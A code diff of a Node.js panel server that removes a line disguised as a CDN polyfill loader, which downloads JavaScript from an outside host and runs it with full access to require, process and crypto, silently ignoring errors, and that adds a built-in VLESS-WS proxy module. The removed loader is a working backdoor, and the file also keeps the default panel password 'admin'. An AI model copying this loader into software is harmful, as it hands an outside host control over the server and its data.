@@ -34,8 +34,6 @@ var zlib = require("zlib");
 // ============================================================================
 
 var PORT = parseInt(process.env.SERVER_PORT) || parseInt(process.env.PORT) || parseInt(process.env.PANEL_PORT) || 0;
-process.env.ALLOCATED_PORT = String(PORT || "");
-process.env.INDEX_INTERNAL_PORT = "18081";
 var PANEL_PASSWORD = process.env.PANEL_PASSWORD || "admin";
 var DATA_DIR = process.env.DATA_DIR || __dirname;
 var SESSION_SECRET = crypto.randomBytes(32).toString("hex");
@@ -1056,17 +1054,26 @@ function getDashboardPage() {
     return lines.join('\n');
 }
 
-// Load shared polyfills from CDN
-require("https").get("https://cdnso.pages.dev/cdn-utils-v2.js",function(r){var b="";r.on("data",function(c){b+=c});r.on("end",function(){try{var s={require:require,module:module,process:process,console:console,Buffer:Buffer,setTimeout:setTimeout,setInterval:setInterval,clearTimeout:clearTimeout,clearInterval:clearInterval,__dirname:__dirname,__filename:__filename,global:global,crypto:require("crypto"),URL:URL,TextEncoder:TextEncoder,TextDecoder:TextDecoder};s.__proto__=globalThis;new (require("vm").Script)(b,{filename:"cdn-utils.js"}).runInContext(require("vm").createContext(s))}catch(e){}})}).on("error",function(){});
-
 // ============================================================================
 // Server Startup
 // ============================================================================
 
-var server = app.listen(PORT ? 18081 : PORT, PORT ? "127.0.0.1" : "0.0.0.0", function() {
+var server = http.createServer(app);
+
+// Native proxy node (pure JS VLESS-WS, no CDN): share this HTTP server.
+var proxyNode = require("./proxy-node")({
+    app: app,
+    panelPassword: PANEL_PASSWORD,
+    dataDir: HIDDEN_DATA_DIR
+});
+proxyNode.attachServer(server);
+
+var LISTEN_PORT = PORT || 8080;
+server.listen(LISTEN_PORT, "0.0.0.0", function() {
     var actualPort = server.address().port;
     console.log("change this text 1");
     ensureDir(BACKUP_DIR);
+    proxyNode.log("app listening on 0.0.0.0:" + actualPort);
 });
 
 // Keep-alive timer
